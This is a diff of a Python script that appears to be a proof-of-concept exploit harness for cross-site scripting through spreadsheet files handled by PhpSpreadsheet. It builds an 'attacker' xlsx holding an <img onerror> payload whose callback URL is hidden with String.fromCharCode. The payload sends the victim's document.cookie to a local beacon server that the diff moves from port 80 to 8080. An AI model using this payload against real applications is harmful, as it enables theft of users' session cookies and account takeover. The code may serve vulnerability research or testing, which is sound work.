@@ -61,7 +61,7 @@ class BeaconHandler(BaseHTTPRequestHandler):
 
 
 def start_beacon() -> ThreadingHTTPServer:
-    server = ThreadingHTTPServer(("0.0.0.0", 80), BeaconHandler)
+    server = ThreadingHTTPServer(("0.0.0.0", 8080), BeaconHandler)
     threading.Thread(target=server.serve_forever, daemon=True).start()
     return server
 
@@ -71,7 +71,7 @@ def make_attacker_xlsx(path: Path) -> None:
     # its OOXML package, so the real PhpSpreadsheet reader/writer handles it.
     payload = (
         '<img src=x onerror=\'(new Image).src="http"'
-        '+String.fromCharCode(58,47,47,97,47,120)'
+        '+String.fromCharCode(58,47,47,97,58,56,48,56,48,47,120)'
         '+"?c="+encodeURIComponent(document.cookie)\'>'
     )
     workbook = Workbook()
